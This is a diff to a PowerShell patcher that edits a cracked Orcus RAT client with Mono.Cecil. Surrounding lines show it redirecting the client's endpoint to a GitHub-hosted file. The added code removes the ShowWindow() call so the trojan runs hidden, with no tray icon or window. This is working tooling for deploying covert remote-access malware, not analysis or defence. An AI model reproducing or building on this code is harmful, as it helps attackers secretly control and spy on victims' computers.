@@ -23,7 +23,8 @@ param(
     [string]$Libraries = 'C:\Users\procat\Documents\spy\sample\orcus131\extracted\Orcus RAT v1.3.1 Cracked by Wardow\libraries',
     [string]$Repo = 'procatt182/middlemrepo',
     [string]$File = 'sw.txt',
-    [string]$Ref = 'main'
+    [string]$Ref = 'main',
+    [switch]$KeepWindow
 )
 
 $ErrorActionPreference = 'Stop'
@@ -96,7 +97,28 @@ foreach ($ins in $cctor.Body.Instructions) {
 }
 if ($replaced -ne 1) { throw "endpoint slot not found (replaced=$replaced)" }
 
-# 3. Write and verify
+# 3. Hide the client (same IL edit as the 'Orcus Patcher' build plugin:
+#    drop the ShowWindow() call at the end of OrcusApplicationContext..ctor,
+#    so no tray icon and no form ever appears).
+if (-not $KeepWindow) {
+    $appCtx = $asm.MainModule.Types | Where-Object { $_.FullName -eq 'Orcus.OrcusApplicationContext' }
+    if (-not $appCtx) { throw 'OrcusApplicationContext not found' }
+    $ctor = $appCtx.Methods | Where-Object { $_.Name -eq '.ctor' }
+    $ins = $ctor.Body.Instructions
+    $callIndex = -1
+    for ($i = 0; $i -lt $ins.Count; $i++) {
+        if ($ins[$i].OpCode.Name -eq 'call' -and $ins[$i].Operand -and
+            $ins[$i].Operand.Name -eq 'ShowWindow') { $callIndex = $i; break }
+    }
+    if ($callIndex -lt 0) { throw 'ShowWindow call not found in OrcusApplicationContext..ctor' }
+    $ins.RemoveAt($callIndex)
+    if ($callIndex -gt 0 -and $ins[$callIndex - 1].OpCode.Name -eq 'ldarg.0') {
+        $ins.RemoveAt($callIndex - 1)
+    }
+    Write-Host '[+] ShowWindow() removed - client runs hidden'
+}
+
+# 4. Write and verify
 $wp = [Mono.Cecil.WriterParameters]::new()
 $asm.Write($OutExe, $wp)
 Write-Host "[+] patched -> $OutExe"
